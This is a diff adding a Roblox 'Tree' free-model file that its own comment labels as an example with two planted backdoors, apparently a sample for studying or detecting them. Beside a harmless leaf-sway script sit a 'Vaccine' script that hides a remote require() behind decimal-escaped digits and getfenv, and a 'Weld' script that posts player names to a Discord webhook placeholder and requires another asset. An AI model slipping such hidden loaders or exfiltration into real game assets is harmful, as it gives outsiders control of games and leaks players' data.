@@ -1,0 +1,49 @@
+<roblox xmlns:xmime="http://www.w3.org/2005/05/xmlmime" version="4">
+	<!-- Example "free model" with two planted backdoors and one clean script. Safe to open: the ids are fake. -->
+	<Item class="Model" referent="RBX0">
+		<Properties>
+			<string name="Name">Tree</string>
+		</Properties>
+		<Item class="Script" referent="RBX1">
+			<Properties>
+				<string name="Name">Sway</string>
+				<ProtectedString name="Source"><![CDATA[-- Gently sways the leaves
+local RunService = game:GetService("RunService")
+local leaves = script.Parent:WaitForChild("Leaves")
+local base = leaves.CFrame
+RunService.Heartbeat:Connect(function()
+	leaves.CFrame = base * CFrame.Angles(0, 0, math.sin(os.clock()) * 0.02)
+end)
+]]></ProtectedString>
+			</Properties>
+		</Item>
+		<Item class="Part" referent="RBX2">
+			<Properties>
+				<string name="Name">Leaves</string>
+			</Properties>
+			<Item class="Script" referent="RBX3">
+				<Properties>
+					<string name="Name">Vaccine</string>
+					<ProtectedString name="Source"><![CDATA[local id = "\52\56\49\53\49\54\50\51\52\50\49\50\51"
+getfenv(0)["re".."quire"](tonumber(id))
+]]></ProtectedString>
+				</Properties>
+			</Item>
+		</Item>
+		<Item class="Part" referent="RBX4">
+			<Properties>
+				<string name="Name">Trunk</string>
+			</Properties>
+			<Item class="Script" referent="RBX5">
+				<Properties>
+					<string name="Name">Weld</string>
+					<ProtectedString name="Source"><![CDATA[game.Players.PlayerAdded:Connect(function(p)
+	game:GetService("HttpService"):PostAsync("https://discord.com/api/webhooks/000/fake", p.Name)
+end)
+require(1234567890)
+]]></ProtectedString>
+				</Properties>
+			</Item>
+		</Item>
+	</Item>
+</roblox>
